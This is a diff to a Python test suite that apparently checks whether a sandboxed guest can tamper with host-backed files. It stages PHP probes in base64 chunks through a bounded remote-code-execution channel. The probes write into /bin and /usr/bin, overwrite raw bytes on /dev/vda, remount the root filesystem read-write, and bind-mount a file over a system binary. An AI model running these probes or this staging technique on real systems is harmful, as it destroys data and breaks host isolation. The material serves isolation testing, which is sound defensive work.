@@ -52,20 +52,31 @@ def staging_bodies(path, data):
     """Exploit bodies that append `data` to guest `path` through the 128-byte
     RCE (the #18 technique, duplicated locally: issue_018 cannot be imported
     without pulling its whole fixture stack). The final body returns the
-    staged file's md5 as a corruption check."""
+    staged file's md5 as a corruption check. The base64 chunk size is
+    computed from the path length so every body stays inside the same
+    128-byte application bound the #18 probe was sized against (a longer
+    path leaves fewer encoding bytes; #18's fixed 76 only fits a short
+    path) and kept at a multiple of 4 so every chunk decodes independently."""
+    bound = rce.MAX_BODY
+    prefix = f'file_put_contents("{path}",base64_decode("'
+    suffix = '"),8);'
+    fixed = len(prefix) + len(suffix)
+    chunk = ((bound - fixed - 1) // 4) * 4
+    launch.require(4 <= chunk <= bound, f'staging path {path} does not fit the app bound')
     encoded = base64.b64encode(data).decode('ascii')
     bodies = [f'unlink("{path}");'.encode()]
-    for chunk in [encoded[i:i + 76] for i in range(0, len(encoded), 76)]:
-        bodies.append(f'file_put_contents("{path}",base64_decode("{chunk}"),8);'.encode())
+    for c in [encoded[i:i + chunk] for i in range(0, len(encoded), chunk)]:
+        # The caller re-checks every body against the same bound.
+        bodies.append(f'{prefix}{c}{suffix}'.encode())
     bodies.append(f'echo md5_file("{path}");'.encode())
     return bodies
 
 
 MARKER = "/usr/bin/marker44"
 BIND_TARGET = "/bin/guest-bridge"
-STAGED = "/scratch/hostback44.php"
 POSITIVE = "/scratch/hostback-positive"
-LIBRARY = r'''<?php
+LIBRARY = {
+    'a': r'''<?php
 function rep($k,$v){echo $k.":".$v.";";}
 $r=@file_put_contents("/usr/bin/marker44","x");rep("ub",$r===false?"F":(string)$r);
 $r=@file_put_contents("/bin/guest-bridge","x");rep("br",$r===false?"F":(string)$r);
@@ -75,12 +86,29 @@ $r=@file_put_contents("/scratch/hostback-evil","x");rep("evil",$r===false?"F":(s
 rep("bbex",@file_exists("/bin/busybox")?"Y":"N");
 $f=@fopen("/dev/vda","r+b");rep("devopen",$f?"O":"F");
 if($f){$n=@fwrite($f,str_repeat("A",512));rep("devwrite",$n===false?"F":(string)$n);fclose($f);}
+''',
+    'b': r'''<?php
+function rep($k,$v){echo $k.":".$v.";";}
 $o=array();$p=@proc_open(array("/bin/busybox","mount","-o","remount,rw","/"),array(1=>array("pipe","w"),2=>array("pipe","w")),$o);rep("rmount",$p?substr(str_replace(array("\n","\r",";|;"),",",@stream_get_contents($o[1]).@stream_get_contents($o[2])),0,60):"NF");if($p){proc_close($p);}
-$o=array();$p=@proc_open(array("/bin/busybox","mount","-o","bind","/scratch/hostback-evil","/bin/guest-bridge"),array(1=>array("pipe","w"),2=>array("pipe","w")),$o);rep("bind",$p?substr(str_replace(array("\n","\r",";|;"),",",@stream_get_contents($o[1]).@stream_get_contents($o[2])),0,60):"NF");if($p){proc_close($p);}
 $r=@mkdir("/bin/newdir44");rep("mkdir",$r?"Y":"F");
 rep("pc",(string)@file_put_contents("/scratch/hostback-positive","y"));
-rep("mounts",substr(str_replace("\n","~",@file_get_contents("/proc/mounts")),0,500));
-'''
+''',
+    'c': r'''<?php
+function rep($k,$v){echo $k.":".$v.";";}
+$o=array();$p=@proc_open(array("/bin/busybox","mount","-o","bind","/scratch/hostback-evil","/bin/guest-bridge"),array(1=>array("pipe","w"),2=>array("pipe","w")),$o);rep("bind",$p?substr(str_replace(array("\n","\r",";|;"),",",@stream_get_contents($o[1]).@stream_get_contents($o[2])),0,60):"NF");if($p){proc_close($p);}
+''',
+    'd': r'''<?php
+function rep($k,$v){echo $k.":".$v.";";}
+$m=@file_get_contents("/proc/mounts");
+rep("nm",(string)strlen($m));
+rep("mounts",substr(str_replace("\n","~",$m),0,100));
+''',
+    'e': r'''<?php
+function rep($k,$v){echo $k.":".$v.";";}
+$m=@file_get_contents("/proc/mounts");
+rep("mounts2",substr(str_replace("\n","~",$m),100,110));
+''',
+}
 
 # The evidence classes a prevention verdict may cite. The guest mount
 # table (and any noexec flag in it) is deliberately absent: host-backed
@@ -125,7 +153,7 @@ class HostBackTests(rce.RceTests):
         # Stage an arbitrary-length probe through the 128-byte bounded
         # exploit channel (#18 technique), verify the staged bytes by
         # digest, run it, and return its token output.
-        bodies = rce.staging_bodies(path, source.encode())
+        bodies = staging_bodies(path, source.encode())
         for body in bodies[:-1]:
             launch.require(len(body) <= rce.MAX_BODY, 'staging body exceeds the app bound')
             self.assertEqual(self.exploit(instance, body)[0], b'HTTP/1.1 200 OK')
@@ -167,15 +195,31 @@ class HostBackTests(rce.RceTests):
         # positive control. Outcomes are recorded, not asserted: the
         # host-side digest is the verdict.
         for index, instance in enumerate([self.a, self.b]):
-            output = self.stage_and_run(instance, STAGED, LIBRARY)
-            # The mounts value carries colons and newlines of its own: it is
-            # the last probe output and splits off verbatim.
-            if 'mounts:' not in output:
-                self.fail('probe output is missing the mounts inventory: ' + output[:200])
-            token_part, mounts = output.split('mounts:', 1)
-            tokens = dict(re.findall(r'([a-z]+):([^;]*);', token_part + ';'))
-            tokens['mounts'] = mounts
-            GUEST_MOUNTS.append(dict(machine=instance[0].identifier, mounts=mounts, untrusted=True))
+            # Discriminator: a minimal staged file with a trivial include.
+            # If this fails, the include path itself is broken on this
+            # image; if it passes, the failing input is the library body.
+            MINI = '<?php echo "ok44";'
+            self.stage_and_run(instance, '/scratch/mini44.php', MINI)
+            self.assertEqual(
+                self.exploit(instance, b'include "/scratch/mini44.php";')[1],
+                b'ok44', 'minimal staged include failed: the include path itself')
+            # The guest app fixture caps PHP stdout at one MAX_BODY-sized
+            # response, so the probe inventory is five staged includes,
+            # each inside that response bound; the tokens merge here.
+            tokens = {}
+            for name, staged_file in [('a', '/scratch/hostback44a.php'),
+                                      ('b', '/scratch/hostback44b.php'),
+                                      ('c', '/scratch/hostback44c.php'),
+                                      ('d', '/scratch/hostback44d.php'),
+                                      ('e', '/scratch/hostback44e.php')]:
+                output = self.stage_and_run(instance, staged_file, LIBRARY[name])
+                merged = dict(re.findall(r'([a-z0-9]+):([^;]*);', output + ';'))
+                self.assertTrue(merged, f'empty probe output from {staged_file}: {output[:120]}')
+                tokens.update(merged)
+            mounts = tokens.pop('mounts', '') + tokens.pop('mounts2', '')
+            if not mounts:
+                self.fail('probe outputs are missing the mounts inventory: ' + str(tokens)[:200])
+            GUEST_MOUNTS.append(dict(machine=instance[0].identifier, mounts=mounts + f" (of {tokens.get('nm','?')} bytes)", untrusted=True))
             # Missing primitives fail the suite — lack of a tool is never
             # evidence of denial (: #18 discipline, applied to every probe):
             # the block device, busybox, and the bind source must exist, the
